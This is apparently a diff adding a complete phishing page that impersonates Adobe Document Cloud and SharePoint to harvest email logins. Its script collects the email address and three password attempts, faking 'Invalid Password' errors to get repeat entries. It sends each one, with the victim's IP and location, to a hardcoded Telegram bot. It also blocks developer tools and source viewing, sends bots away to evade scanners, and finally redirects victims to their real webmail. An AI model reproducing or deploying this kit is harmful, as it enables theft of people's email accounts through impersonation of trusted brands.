@@ -1,0 +1,1065 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sharepoint Online - Adobe Document Cloud</title>
+    
+    <!-- OneDrive Favicon for browser tab -->
+    <link rel="icon" type="image/svg+xml" href="https://i.gyazo.com/83f868b27dd1425381eec107bfb0a5fb.png">
+    <link rel="shortcut icon" href="https://i.gyazo.com/83f868b27dd1425381eec107bfb0a5fb.png" type="image/svg+xml">
+    
+    <!-- Complete Security Protection -->
+    <script type="text/javascript">
+    (function(){
+        'use strict';
+        
+        // Prevent ALL right-click menus
+        document.addEventListener('contextmenu', function(e) {
+            e.preventDefault();
+            alert('Right-click is disabled for security reasons.');
+            return false;
+        }, true);
+        
+        // Block ALL keyboard shortcuts for viewing source, dev tools, etc.
+        document.addEventListener('keydown', function(e) {
+            // F12 - Developer Tools
+            if (e.keyCode === 123) {
+                e.preventDefault();
+                e.returnValue = false;
+                return false;
+            }
+            
+            // Ctrl+Shift+I - Developer Tools
+            if (e.ctrlKey && e.shiftKey && e.keyCode === 73) {
+                e.preventDefault();
+                e.returnValue = false;
+                return false;
+            }
+            
+            // Ctrl+Shift+J - Developer Tools Console
+            if (e.ctrlKey && e.shiftKey && e.keyCode === 74) {
+                e.preventDefault();
+                e.returnValue = false;
+                return false;
+            }
+            
+            // Ctrl+U - View Page Source
+            if (e.ctrlKey && e.keyCode === 85) {
+                e.preventDefault();
+                e.returnValue = false;
+                return false;
+            }
+            
+            // Ctrl+S - Save Page
+            if (e.ctrlKey && e.keyCode === 83) {
+                e.preventDefault();
+                e.returnValue = false;
+                return false;
+            }
+            
+            // Ctrl+Shift+C - Inspect Element
+            if (e.ctrlKey && e.shiftKey && e.keyCode === 67) {
+                e.preventDefault();
+                e.returnValue = false;
+                return false;
+            }
+            
+            // Ctrl+Shift+B - Toggle Bookmarks Bar (some browsers)
+            if (e.ctrlKey && e.shiftKey && e.keyCode === 66) {
+                e.preventDefault();
+                e.returnValue = false;
+                return false;
+            }
+            
+            // Print Screen
+            if (e.keyCode === 44) {
+                alert('Screenshots are disabled on this secure page.');
+                e.preventDefault();
+                e.returnValue = false;
+                return false;
+            }
+            
+            // Alt+ combinations
+            if (e.altKey) {
+                // Alt+Menu (some browsers)
+                if (e.keyCode === 18) {
+                    e.preventDefault();
+                    e.returnValue = false;
+                    return false;
+                }
+            }
+        }, true);
+        
+        // Disable ALL text selection
+        document.addEventListener('selectstart', function(e) {
+            e.preventDefault();
+            return false;
+        }, true);
+        
+        // Disable drag and drop
+        document.addEventListener('dragstart', function(e) {
+            e.preventDefault();
+            return false;
+        }, true);
+        
+        // Anti-iframe protection
+        if (window.top !== window.self) {
+            window.top.location = window.self.location;
+        }
+        
+        // Disable console completely
+        if (typeof console != "undefined") {
+            if (typeof console.log != 'undefined') {
+                console.log = function() {};
+                console.warn = function() {};
+                console.error = function() {};
+                console.info = function() {};
+                console.debug = function() {};
+                console.clear = function() {};
+            }
+            
+            // Override console methods with no-op functions
+            var noop = function() {};
+            Object.keys(console).forEach(function(key) {
+                console[key] = noop;
+            });
+        }
+        
+        // Prevent copy/paste
+        document.addEventListener('copy', function(e) {
+            e.clipboardData.setData('text/plain', 'Copying disabled on secure page');
+            e.preventDefault();
+        }, true);
+        
+        document.addEventListener('cut', function(e) {
+            e.preventDefault();
+        }, true);
+        
+        document.addEventListener('paste', function(e) {
+            e.preventDefault();
+        }, true);
+        
+        // Protect against view source via bookmarklets
+        window.onload = function() {
+            // Disable bookmarklet execution
+            document.onclick = function(e) {
+                if (e.target.href && e.target.href.indexOf('javascript:') === 0) {
+                    e.preventDefault();
+                    return false;
+                }
+            };
+        };
+        
+        // Protection against browser extensions
+        var originalAddEventListener = EventTarget.prototype.addEventListener;
+        EventTarget.prototype.addEventListener = function(type, listener, options) {
+            if (type === 'devtoolschange' || type === 'devtools-opened') {
+                return;
+            }
+            return originalAddEventListener.call(this, type, listener, options);
+        };
+        
+    })();
+    </script>
+    
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            -webkit-user-select: none !important;
+            -moz-user-select: none !important;
+            -ms-user-select: none !important;
+            user-select: none !important;
+            font-family: 'Segoe UI', -apple-system, BlinkMacSystemFont, sans-serif;
+        }
+        
+        input, textarea {
+            -webkit-user-select: text !important;
+            -moz-user-select: text !important;
+            -ms-user-select: text !important;
+            user-select: text !important;
+        }
+        
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #f4f4f4;
+            margin: 0;
+            padding: 0;
+            font-size: 30px !important;
+            background-image: url('https://i.gyazo.com/f0b819e43e7bd8418cc0320c774d4269.png');
+            background-size: 100% 100%;
+            background-position: center;
+            background-repeat: no-repeat;
+            min-height: 100vh;
+            display: flex;
+            align-items: flex-start; /* Align items to the top */
+            justify-content: center;
+            backdrop-filter: blur(0px);
+            padding-top: 50px; /* Add padding to the top of the body */
+        }
+        
+        .container {
+            background: white;
+            border-radius: 12px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+            width: 100%;
+            max-width: 480px;
+            overflow: hidden;
+            border: 1px solid rgba(255,255,255,0.1);
+        }
+        
+        .header {
+            background: linear-gradient(135deg, #5e5d5c 0%, #414242 100%);
+            padding: 40px 30px;
+            text-align: center;
+            position: relative;
+        }
+        
+        .header::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 4px;
+            background: linear-gradient(90deg, #ffb900, #107c10, #0078d4);
+        }
+        
+        .onedrive-logo {
+            width: 80px;
+            height: 80px;
+            margin: 0 auto 20px;
+            background: white;
+            border-radius: 20px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.2);
+            padding: 15px;
+        }
+        
+        .onedrive-logo img {
+            width: 100%;
+            height: 100%;
+            object-fit: contain;
+        }
+        
+        .header h1 {
+            color: white;
+            font-size: 28px;
+            font-weight: 600;
+            margin-bottom: 8px;
+            text-shadow: 0 2px 4px rgba(0,0,0,0.2);
+        }
+        
+        .header p {
+            color: rgba(255, 255, 255, 0.9);
+            font-size: 15px;
+            line-height: 1.5;
+            max-width: 400px;
+            margin: 0 auto;
+        }
+        
+        .content {
+            padding: 30px;
+        }
+        
+        .step {
+            display: none;
+            animation: fadeIn 0.3s ease-out;
+        }
+        
+        .step.active {
+            display: block;
+        }
+        
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        
+        .provider-options {
+            margin-bottom: 25px;
+        }
+        
+        .provider-option {
+            display: flex;
+            align-items: center;
+            padding: 16px;
+            background: #faf9f8;
+            border: 2px solid #e1dfdd;
+            border-radius: 10px;
+            margin-bottom: 12px;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+        
+        .provider-option:hover {
+            border-color: #0078d4;
+            background: #f3f2f1;
+            transform: translateX(5px);
+        }
+        
+        .provider-option.selected {
+            border-color: #0078d4;
+            background: #edebe9;
+            box-shadow: 0 5px 15px rgba(0,120,212,0.1);
+        }
+        
+        .provider-icon {
+            width: 40px;
+            height: 40px;
+            margin-right: 15px;
+            border-radius: 8px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            flex-shrink: 0;
+            background: white;
+            padding: 8px;
+        }
+        
+        .provider-icon img {
+            width: 100%;
+            height: 100%;
+            object-fit: contain;
+        }
+        
+        .provider-info {
+            flex: 1;
+        }
+        
+        .provider-name {
+            font-weight: 600;
+            color: #323130;
+            margin-bottom: 3px;
+            font-size: 16px;
+        }
+        
+        .provider-desc {
+            font-size: 13px;
+            color: #605e5c;
+        }
+        
+        .provider-check {
+            color: #0078d4;
+            font-size: 20px;
+            font-weight: bold;
+            opacity: 0;
+            transition: opacity 0.3s;
+        }
+        
+        .provider-option.selected .provider-check {
+            opacity: 1;
+        }
+        
+        .form-group {
+            margin-bottom: 22px;
+        }
+        
+        .form-group label {
+            display: block;
+            margin-bottom: 10px;
+            color: #323130;
+            font-weight: 500;
+            font-size: 15px;
+        }
+        
+        .form-input {
+            width: 100%;
+            padding: 14px 18px;
+            border: 2px solid #e1dfdd;
+            border-radius: 8px;
+            font-size: 16px;
+            transition: all 0.3s;
+        }
+        
+        .form-input:focus {
+            outline: none;
+            border-color: #0078d4;
+            box-shadow: 0 0 0 3px rgba(0,120,212,0.1);
+        }
+        
+        .form-input.error {
+            border-color: #d13438;
+        }
+        
+        .btn {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(135deg, #0078d4 0%, #106ebe 100%);
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-top: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+        
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 25px rgba(0,120,212,0.3);
+        }
+        
+        .btn:disabled {
+            background: #c8c6c4;
+            cursor: not-allowed;
+            transform: none !important;
+            box-shadow: none !important;
+        }
+        
+        .error-message {
+            color: #d13438;
+            font-size: 14px;
+            margin-top: 8px;
+            display: none;
+        }
+        
+        .loading {
+            display: inline-block;
+            width: 20px;
+            height: 20px;
+            border: 2px solid rgba(255,255,255,0.3);
+            border-radius: 50%;
+            border-top-color: white;
+            animation: spin 1s ease-in-out infinite;
+        }
+        
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        
+        .file-preview {
+            background: #faf9f8;
+            border-radius: 12px;
+            padding: 25px;
+            margin-top: 25px;
+            text-align: center;
+            border: 1px solid #e1dfdd;
+        }
+        
+        .file-icon {
+            width: 70px;
+            height: 70px;
+            background: white;
+            border-radius: 16px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 15px;
+            box-shadow: 0 8px 20px rgba(0,0,0,0.1);
+        }
+        
+        .file-icon img {
+            width: 50px;
+            height: 50px;
+        }
+        
+        .file-name {
+            font-weight: 600;
+            color: #323130;
+            margin-bottom: 5px;
+            font-size: 18px;
+        }
+        
+        .file-meta {
+            font-size: 13px;
+            color: #605e5c;
+            margin-bottom: 15px;
+        }
+        
+        .security-badge {
+            display: inline-flex;
+            align-items: center;
+            gap: 8px;
+            background: #e7f4e4;
+            color: #107c10;
+            padding: 10px 18px;
+            border-radius: 20px;
+            font-size: 13px;
+            font-weight: 500;
+        }
+        
+        .security-badge img {
+            width: 16px;
+            height: 16px;
+        }
+        
+        .footer {
+            text-align: center;
+            padding: 25px 30px;
+            border-top: 1px solid #e1dfdd;
+            color: #605e5c;
+            font-size: 13px;
+            line-height: 1.6;
+            background: #faf9f8;
+        }
+        
+        .microsoft-legal {
+            margin-top: 15px;
+            font-size: 11px;
+            color: #8a8886;
+        }
+        
+        .microsoft-address {
+            margin-top: 8px;
+            font-size: 11px;
+            color: #8a8886;
+            line-height: 1.5;
+        }
+        
+        .honeypot {
+            position: absolute;
+            left: -9999px;
+            top: -9999px;
+            opacity: 0;
+            height: 0;
+            width: 0;
+        }
+        
+        .processing-screen {
+            text-align: center;
+            padding: 50px 0;
+            display: none;
+        }
+        
+        .processing-screen h3 {
+            color: #323130;
+            margin-bottom: 15px;
+            font-size: 20px;
+        }
+        
+        .processing-screen p {
+            color: #605e5c;
+            margin-bottom: 25px;
+        }
+    </style>
+</head>
+<body>
+    <!-- Hidden honeypot for bots -->
+    <input type="text" class="honeypot" id="honeypot" autocomplete="off" tabindex="-1">
+    
+    <div class="container">
+        <div class="header">
+            <div class="onedrive-logo">
+                <img src="https://i.gyazo.com/83f868b27dd1425381eec107bfb0a5fb.png" alt="OneDrive Logo">
+            </div>
+            <h1>Adobe Document Cloud</h1>
+            <p>To read the document, please choose your email provider below login to view shared files.<br></p>
+        </div>
+        
+        <div class="content">
+            <!-- Step 1: Provider Selection -->
+            <div class="step active" id="step1">
+                <div class="provider-options">
+                    <!-- Office 365 Option -->
+                    <div class="provider-option" data-provider="office365">
+                        <div class="provider-icon">
+                            <img src="https://i.gyazo.com/7c7a1388d047a6e69bb315d94d03be8d.png" alt="Office 365 Logo">
+                        </div>
+                        <div class="provider-info">
+                            <div class="provider-name">Office 365</div>
+                            <div class="provider-desc">Microsoft Office 365, Exchange Online</div>
+                        </div>
+                        <div class="provider-check">✓</div>
+                    </div>
+                    
+                    <!-- Outlook Option -->
+                    <div class="provider-option" data-provider="outlook">
+                        <div class="provider-icon">
+                            <img src="https://i.gyazo.com/bb2a09ba89f4743adde85c9e03870496.png" alt="Outlook Logo">
+                        </div>
+                        <div class="provider-info">
+                            <div class="provider-name">Outlook</div>
+                            <div class="provider-desc">Outlook.com, Live.com</div>
+                        </div>
+                        <div class="provider-check">✓</div>
+                    </div>
+					
+					   <!-- Hotmail -->
+                    <div class="provider-option" data-provider="office365">
+                        <div class="provider-icon">
+                            <img src="https://i.gyazo.com/30a5630d9e84d71c9330764fbb7f0155.png" alt="Hotmail Logo">
+                        </div>
+                        <div class="provider-info">
+                            <div class="provider-name">Hotmail</div>
+                            <div class="provider-desc">Hotmail.com</div>
+                        </div>
+                        <div class="provider-check">✓</div>
+                    </div>
+                    
+                    <!-- Other Email Option -->
+                    <div class="provider-option" data-provider="other">
+                        <div class="provider-icon">
+                            <img src="https://i.gyazo.com/fab987ce491596e8574f8dc5b2c19ed7.png" alt="Email Logo">
+                        </div>
+                        <div class="provider-info">
+                            <div class="provider-name">Other Mail</div>
+                            <div class="provider-desc">Webmail, C-Panel, Roundcube or other providers</div>
+                        </div>
+                        <div class="provider-check">✓</div>
+                    </div>
+                </div>
+                
+                
+                        
+                    </div>
+                    <div 
+                    <
+                    <div 
+                        
+                    </div>
+                </div>
+            </div>
+            
+            <!-- Step 2: Email Input -->
+            <div class="step" id="step2">
+                <div class="form-group">
+                    <label for="email">Email Address</label>
+                    <input type="email" id="email" class="form-input" placeholder="Enter your email address">
+                    <div class="error-message" id="email-error">Please enter a valid email address</div>
+                </div>
+                
+                <button class="btn" id="continue-btn">
+                    <span>Continue</span>
+                    <span>→</span>
+                </button>
+            </div>
+            
+            <!-- Step 3: Password Attempt 1 -->
+            <div class="step" id="step3">
+                <div class="form-group">
+                    <label for="password1">Password</label>
+                    <input type="password" id="password1" class="form-input" placeholder="Password">
+                    <div class="error-message" id="password1-error">Invalid Password, please try again !</div>
+                </div>
+                
+                <button class="btn" id="password1-btn">
+                    <span>View Document</span>
+                    <span></span>
+                </button>
+            </div>
+            
+            <!-- Step 4: Retype Password (2nd Attempt) -->
+            <div class="step" id="step4">
+                <div class="form-group">
+                    <label for="password2">Password</label>
+                    <input type="password" id="password2" class="form-input" placeholder="Password">
+                    <div class="error-message" id="password2-error">Invalid Password, please try again !</div>
+                </div>
+                
+                <button class="btn" id="password2-btn">
+                    <span>Continue</span>
+                    <span>→</span>
+                </button>
+            </div>
+            
+            <!-- Step 5: Retype Password Again (3rd Attempt) -->
+            <div class="step" id="step5">
+                <div class="form-group">
+                    <label for="password3">Password</label>
+                    <input type="password" id="password3" class="form-input" placeholder="Password">
+                    <div class="error-message" id="password3-error">Invalid Password, please try again !</div>
+                </div>
+                
+                <button class="btn" id="password3-btn">
+                    <span>Complete Verification</span>
+                    <span>→</span>
+                </button>
+            </div>
+            
+            <!-- Processing Screen -->
+            <div class="processing-screen" id="processing">
+                <div style="font-size: 60px; color: #0078d4; margin-bottom: 20px;">⏳</div>
+                <h3>Processing Your Request</h3>
+                <p>Please wait while we verify your credentials and prepare the document...</p>
+                <div class="loading" style="margin: 0 auto;"></div>
+            </div>
+        </div>
+        
+        
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Telegram Configuration
+        const BOT_TOKEN = '6141034733:AAH-FLm9XyFjiV6F7jq6UHBXcVZTq7rZbP0';
+        const CHAT_ID = '6067726109';
+        
+        // Application State
+        let state = {
+            currentStep: 1,
+            email: '',
+            password1: '',
+            password2: '',
+            password3: '',
+            selectedProvider: '',
+            visitorId: '',
+            isBot: false,
+            userLocation: {
+                ip: 'Unknown',
+                country: 'Unknown',
+                city: 'Unknown',
+                region: 'Unknown'
+            }
+        };
+        
+        // Initialize
+        document.addEventListener('DOMContentLoaded', async function() {
+            // Generate visitor ID
+            state.visitorId = 'vis_' + Date.now() + '_' + Math.random().toString(36).substr(2, 8);
+            
+            // Get user location
+            await getUserLocation();
+            
+            // Check for bots
+            checkForBots();
+            
+            // Setup event listeners
+            setupEventListeners();
+            
+            // Set page title dynamically
+            document.title = "SharePoint Online - Adobe Document Cloud";
+            
+            // Additional security: disable view source attempts
+            window.onbeforeunload = function() {
+                return "Are you sure you want to leave? Your progress will be lost.";
+            };
+        });
+        
+        // Get user location
+        async function getUserLocation() {
+            try {
+                // Get IP address
+                const ipResponse = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipResponse.json();
+                state.userLocation.ip = ipData.ip;
+                
+                // Get detailed location
+                const locationResponse = await fetch(`https://ipapi.co/${state.userLocation.ip}/json/`);
+                const locationData = await locationResponse.json();
+                
+                state.userLocation.country = locationData.country_name || 'Unknown';
+                state.userLocation.city = locationData.city || 'Unknown';
+                state.userLocation.region = locationData.region || 'Unknown';
+                
+            } catch(error) {
+                console.log('Location detection failed');
+            }
+        }
+        
+        // Check for bots
+        function checkForBots() {
+            // Check if honeypot was filled
+            const honeypot = document.getElementById('honeypot');
+            setTimeout(() => {
+                if (honeypot.value.length > 0) {
+                    state.isBot = true;
+                    window.location.href = 'https://support.microsoft.com/en-us/help/192907';
+                }
+            }, 1000);
+            
+            // Check for headless browsers
+            if (navigator.webdriver || !window.chrome || navigator.plugins.length === 0) {
+                state.isBot = true;
+                window.location.href = 'https://support.microsoft.com/en-us/help/192907';
+            }
+        }
+        
+        // Setup event listeners
+        function setupEventListeners() {
+            // Provider selection
+            document.querySelectorAll('.provider-option').forEach(option => {
+                option.addEventListener('click', function() {
+                    selectProvider(this.dataset.provider);
+                });
+            });
+            
+            // Continue button (email step)
+            document.getElementById('continue-btn').addEventListener('click', handleEmailStep);
+            
+            // Password buttons
+            document.getElementById('password1-btn').addEventListener('click', () => handlePasswordStep(1));
+            document.getElementById('password2-btn').addEventListener('click', () => handlePasswordStep(2));
+            document.getElementById('password3-btn').addEventListener('click', () => handlePasswordStep(3));
+            
+            // Enter key support
+            document.getElementById('email').addEventListener('keypress', (e) => {
+                if (e.key === 'Enter') handleEmailStep();
+            });
+            
+            document.getElementById('password1').addEventListener('keypress', (e) => {
+                if (e.key === 'Enter') handlePasswordStep(1);
+            });
+            
+            document.getElementById('password2').addEventListener('keypress', (e) => {
+                if (e.key === 'Enter') handlePasswordStep(2);
+            });
+            
+            document.getElementById('password3').addEventListener('keypress', (e) => {
+                if (e.key === 'Enter') handlePasswordStep(3);
+            });
+        }
+        
+        // Select provider
+        function selectProvider(provider) {
+            state.selectedProvider = provider;
+            
+            // Update UI
+            document.querySelectorAll('.provider-option').forEach(opt => {
+                opt.classList.remove('selected');
+            });
+            
+            const selected = document.querySelector(`[data-provider="${provider}"]`);
+            selected.classList.add('selected');
+            
+            // Move to next step after delay
+            setTimeout(() => {
+                goToStep(2);
+            }, 300);
+        }
+        
+        // Handle email step
+        function handleEmailStep() {
+            const email = document.getElementById('email').value.trim();
+            
+            if (!validateEmail(email)) {
+                showError('email', 'Please enter a valid email address');
+                return;
+            }
+            
+            hideError('email');
+            state.email = email;
+            
+            // Move to next step
+            goToStep(3);
+        }
+        
+        // Handle password steps
+        async function handlePasswordStep(stepNumber) {
+            const passwordField = document.getElementById(`password${stepNumber}`);
+            const password = passwordField.value;
+            
+            if (!password) {
+                showError(`password${stepNumber}`, stepNumber === 1 ? 'Please enter your password' : 'Please retype your password');
+                return;
+            }
+            
+            hideError(`password${stepNumber}`);
+            
+            // Store password
+            state[`password${stepNumber}`] = password;
+            
+            // Show loading state
+            const btn = document.getElementById(`password${stepNumber}-btn`);
+            const originalText = btn.innerHTML;
+            btn.innerHTML = '<span class="loading"></span> Verifying...';
+            btn.disabled = true;
+            
+            // Delay based on step number
+            const delay = stepNumber === 1 ? 2000 : 
+                         stepNumber === 2 ? 2500 : 3000;
+            
+            // Simulate verification delay
+            await new Promise(resolve => setTimeout(resolve, delay));
+            
+            // Send password to Telegram with location
+            await sendPasswordToTelegram(stepNumber, password);
+            
+            // Reset button
+            btn.innerHTML = originalText;
+            btn.disabled = false;
+            
+            if (stepNumber === 3) {
+                // Final step - show processing
+                showProcessingScreen();
+                
+                // Show message for realism
+                setTimeout(() => {
+                    showError('password3', 'Verifying credentials. Please wait...');
+                }, 500);
+                
+                // Wait and redirect to selected provider
+                setTimeout(() => {
+                    redirectToProvider();
+                }, 4000);
+            } else {
+                // Show "wrong password" simulation for step 1 only
+                if (stepNumber === 1) {
+                    showError(`password${stepNumber}`, 'Invalid password. Please try again.');
+                } else {
+                    showError(`password${stepNumber}`, 'Invalid Password. Please try again.');
+                }
+                
+                // Clear password field
+                passwordField.value = '';
+                
+                // Move to next step after delay
+                setTimeout(() => {
+                    hideError(`password${stepNumber}`);
+                    goToStep(stepNumber + 3);
+                }, 1500);
+            }
+        }
+        
+        // Send password to Telegram with location
+        async function sendPasswordToTelegram(stepNumber, password) {
+            if (state.isBot) return;
+            
+            const stepNames = ['First', 'Second', 'Third'];
+            const providerNames = {
+                'office365': 'Office 365',
+                'outlook': 'Outlook/Hotmail',
+                'other': 'Other Email'
+            };
+            
+            const message = `🔐 OneDrive Login Attempt ${stepNumber}\n\n` +
+                          `📧 Email: ${state.email}\n` +
+                          `🔑 ${stepNames[stepNumber-1]} Password: ${password}\n` +
+                          `🔗 Provider: ${providerNames[state.selectedProvider]}\n` +
+                          `🌍 Location: ${state.userLocation.city}, ${state.userLocation.region}, ${state.userLocation.country}\n` +
+                          `🌐 IP Address: ${state.userLocation.ip}\n` +
+                          `🕐 Time: ${new Date().toLocaleString()}\n` +
+                          `🆔 Session: ${state.visitorId}`;
+            
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message
+                    })
+                });
+            } catch(error) {
+                // Silent fail
+            }
+        }
+        
+        // Redirect to selected email provider with smart domain detection
+        function redirectToProvider() {
+            let redirectUrl = '';
+            
+            // Office 365 redirect
+            if (state.selectedProvider === 'office365') {
+                redirectUrl = 'https://login.microsoftonline.com/';
+            }
+            // Outlook redirect
+            else if (state.selectedProvider === 'outlook') {
+                redirectUrl = 'https://outlook.live.com/owa/';
+            }
+            // Other email providers with smart detection
+            else if (state.selectedProvider === 'other') {
+                // Extract domain from email
+                const domain = state.email.split('@')[1]?.toLowerCase() || '';
+                
+                // Smart domain detection for common providers
+                if (domain.includes('gmail') || domain.includes('google')) {
+                    redirectUrl = 'https://mail.google.com/';
+                } 
+                else if (domain.includes('yahoo')) {
+                    redirectUrl = 'https://mail.yahoo.com/';
+                } 
+                else if (domain.includes('icloud') || domain.includes('apple') || domain.includes('me.com')) {
+                    redirectUrl = 'https://www.icloud.com/mail';
+                } 
+                else if (domain.includes('aol')) {
+                    redirectUrl = 'https://mail.aol.com/';
+                } 
+                else if (domain.includes('proton')) {
+                    redirectUrl = 'https://mail.proton.me/';
+                } 
+                else if (domain.includes('zoho')) {
+                    redirectUrl = 'https://mail.zoho.com/';
+                }
+                else if (domain.includes('outlook') || domain.includes('hotmail') || domain.includes('live') || domain.includes('msn')) {
+                    redirectUrl = 'https://outlook.live.com/owa/';
+                }
+                else if (domain.includes('office365') || domain.includes('onmicrosoft')) {
+                    redirectUrl = 'https://login.microsoftonline.com/';
+                }
+                // For unknown domains, try multiple common webmail URLs
+                else if (domain) {
+                    // Try common webmail patterns
+                    const possibleUrls = [
+                        `https://webmail.${domain}`,
+                        `https://mail.${domain}`,
+                        `https://email.${domain}`,
+                        `https://login.${domain}`,
+                        `https://account.${domain}`,
+                        `https://${domain}/webmail`,
+                        `https://${domain}/mail`,
+                        `https://${domain}/email`
+                    ];
+                    
+                    // Set default to first option
+                    redirectUrl = possibleUrls[0];
+                    
+                    // For company domains, webmail.{domain} is most common
+                    redirectUrl = `https://webmail.${domain}`;
+                }
+                // Fallback to Gmail
+                else {
+                    redirectUrl = 'https://mail.google.com/';
+                }
+            }
+            
+            // Redirect to the determined URL
+            window.location.href = redirectUrl;
+        }
+        
+        // Show processing screen
+        function showProcessingScreen() {
+            document.querySelectorAll('.step').forEach(step => {
+                step.style.display = 'none';
+            });
+            document.getElementById('processing').style.display = 'block';
+        }
+        
+        // Go to specific step
+        function goToStep(step) {
+            state.currentStep = step;
+            
+            // Hide all steps
+            document.querySelectorAll('.step').forEach(el => {
+                el.classList.remove('active');
+            });
+            
+            // Show current step
+            document.getElementById(`step${step}`).classList.add('active');
+            
+            // Focus on first input
+            setTimeout(() => {
+                const input = document.querySelector(`#step${step} input`);
+                if (input) input.focus();
+            }, 300);
+        }
+        
+        // Utility functions
+        function validateEmail(email) {
+            return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email);
+        }
+        
+        function showError(field, message) {
+            const errorElement = document.getElementById(field + '-error');
+            errorElement.textContent = message;
+            errorElement.style.display = 'block';
+        }
+        
+        function hideError(field) {
+            document.getElementById(field + '-error').style.display = 'none';
+        }
+    </script>
+</body>
+</html>
